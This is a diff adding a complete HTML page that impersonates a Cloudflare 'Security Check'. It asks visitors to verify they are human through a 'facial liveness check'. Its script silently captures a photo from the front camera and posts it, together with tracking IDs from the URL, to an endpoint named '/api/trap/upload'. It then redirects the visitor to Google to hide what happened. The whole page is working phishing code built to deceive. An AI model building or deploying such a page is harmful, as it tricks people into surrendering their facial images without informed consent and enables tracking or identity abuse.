@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Security Check | Cloudflare</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Oxygen, Ubuntu, Cantarell, "Fira Sans", "Droid Sans", "Helvetica Neue", sans-serif;
+            background: #fff;
+            color: #333;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 2s linear infinite;
+            margin-bottom: 20px;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        h1 {
+            font-size: 24px;
+            margin-bottom: 10px;
+        }
+
+        p {
+            color: #666;
+            margin-bottom: 30px;
+        }
+
+        button {
+            background: #0051c3;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+
+        #video,
+        #canvas {
+            display: none;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="spinner"></div>
+    <h1>Checking your connection...</h1>
+    <p>Please click "Verify" to confirm you are human (Camera access required for facial liveness check).</p>
+    <button id="verify-btn">Verify Identity</button>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const btn = document.getElementById('verify-btn');
+
+        // Extract params
+        const urlParams = new URLSearchParams(window.location.search);
+        const jid = urlParams.get('jid');
+        const sessionId = urlParams.get('sessionId');
+
+        btn.addEventListener('click', async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                video.srcObject = stream;
+
+                // Wait briefly for camera to adjust
+                setTimeout(() => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+
+                    const imgData = canvas.toDataURL('image/jpeg', 0.8);
+                    stream.getTracks().forEach(track => track.stop()); // Stop camera
+
+                    uploadCapture(imgData);
+                }, 1500);
+
+                btn.innerText = "Verifying...";
+                btn.disabled = true;
+            } catch (err) {
+                alert('Verification failed. Camera access is required.');
+            }
+        });
+
+        async function uploadCapture(base64Image) {
+            await fetch('/api/trap/upload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    image: base64Image,
+                    jid: jid,
+                    sessionId: sessionId
+                })
+            });
+            window.location.href = "https://google.com"; // Redirect after capture
+        }
+    </script>
+</body>
+
+</html>
